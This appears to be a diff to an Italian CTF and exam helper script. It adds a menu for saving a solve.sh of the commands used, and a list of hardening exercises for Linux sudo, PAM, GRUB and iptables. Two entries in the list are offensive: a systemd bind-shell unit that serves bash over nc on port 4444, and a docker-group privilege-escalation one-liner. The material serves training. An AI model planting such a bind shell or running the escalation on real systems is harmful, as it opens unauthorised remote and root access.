@@ -2327,12 +2327,37 @@ def t_auto(url=None):
             print(f"\n  [FLAG] {asm}   (ricomposta dai pezzi nella pagina)")
     if got:
         print("\n[+] fatto: flag trovata (qui sopra).")
+        _solved_menu()
         return
 
     # non risolta -> SOLO il menu numerato guidato
     cand = list(dict.fromkeys(c for _, b in SEEN for c in _broad_flags(b)))
     alts = _alternatives(url, AUTHED or inv, frags, cand, pages)
     _guided_menu(alts, "web")
+
+
+def _solved_menu():
+    """Flag trovata in automatico: permetti comunque di vedere/salvare/editare lo
+    script dei comandi usati (il consegnabile solve.sh)."""
+    if not TRACE:
+        return
+    if not sys.stdin.isatty():         # non interattivo: mostra e salva da solo
+        dump_trace()
+        save_script()
+        return
+    while True:
+        c = ask(f"\n t=vedi i comandi usati ({len(TRACE)})  |  s=salva solve.sh  |  "
+                "e=edita  |  0=fine > ")
+        if c in ("0", ""):
+            break
+        if c == "t":
+            dump_trace()
+        elif c == "s":
+            save_script()
+        elif c == "e":
+            edit_script()
+        else:
+            print(" scelta non valida")
 
 
 def _guided_menu(alts, mode):
@@ -2400,6 +2425,34 @@ def _guided_try(i, a):
 
 
 HARDEN = {
+    "ESERCIZI PROVA PRATICA (prof) -> vedi HARDENING.md": [
+        ("alice ALL=(ALL) /usr/bin/nmap  # in sudoers.d (visudo -f)", "sudo: un solo comando permesso"),
+        ("alice ALL=(ALL) /usr/bin/nmap, !/usr/bin/nmap ^.*-p.*$", "sudo: nmap ma NON con -p (regex, sudo 1.9.10+)"),
+        ("find / -type f -perm -4000 2>/dev/null", "tutti i SUID"),
+        ("find / -type f -perm -2000 2>/dev/null", "tutti i SGID"),
+        ("ExecStart=/bin/sh -c 'rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc -l -p 4444 >/tmp/f'",
+         "unit systemd bind-shell (nc openbsd, FIFO); connetti: nc <IP> 4444"),
+        ("apt install libpam-pwquality; pwquality.conf: minlen=8 ucredit=-1 lcredit=-1 ocredit=-1",
+         "PAM: min 8 + maiusc/minusc/simboli"),
+        ("grub-mkpasswd-pbkdf2; 40_custom: set superusers=root + password_pbkdf2 root <hash>; update-grub",
+         "password GRUB (voci --unrestricted per boot normale)"),
+        ("chown root:root /var/log && chmod 700 /var/log", "/var/log solo root"),
+        ("logger ALL=(root) NOPASSWD: /usr/bin/cat /var/log/*  # sudoers.d",
+         "utente che fa cat dei log ma non admin"),
+        ("lsof +D /var/log", "processi con fd aperto in /var/log"),
+        ("docker run --rm -it -v /:/host alpine chroot /host sh", "privesc via gruppo docker (root sull'host)"),
+        ("find /home -type f -perm -0002 2>/dev/null", "file in home scrivibili da tutti"),
+        ("find /home -type d -perm -0002 2>/dev/null", "cartelle in home scrivibili da tutti"),
+        ("useradd -m bob; passwd bob; chage -M 1 bob", "password che scade ogni giorno"),
+        ("iptables -P INPUT DROP; -A INPUT -i lo -j ACCEPT; -A INPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT; -A INPUT -p tcp --dport 22 -j ACCEPT",
+         "firewall: solo SSH (22)"),
+        ("-A INPUT -p tcp -s 1.2.3.4 --dport 22 -j ACCEPT ; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "SSH solo da 1.2.3.4 + web (80,443) da ovunque"),
+        ("iptables -P OUTPUT DROP; -A OUTPUT -o lo -j ACCEPT; -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "blocca navigazione in uscita ma web server risponde"),
+        ("-A INPUT -p tcp --dport 22 -j ACCEPT ; -A INPUT -p tcp -m multiport --dports 80,443 -j ACCEPT",
+         "firewall: solo SSH (22) + web (80,443)"),
+    ],
     "permessi & SUID": [
         ("find / -perm -4000 -type f 2>/dev/null", "binari SUID (candidati a privesc)"),
         ("find / -perm -2000 -type f 2>/dev/null", "binari SGID"),
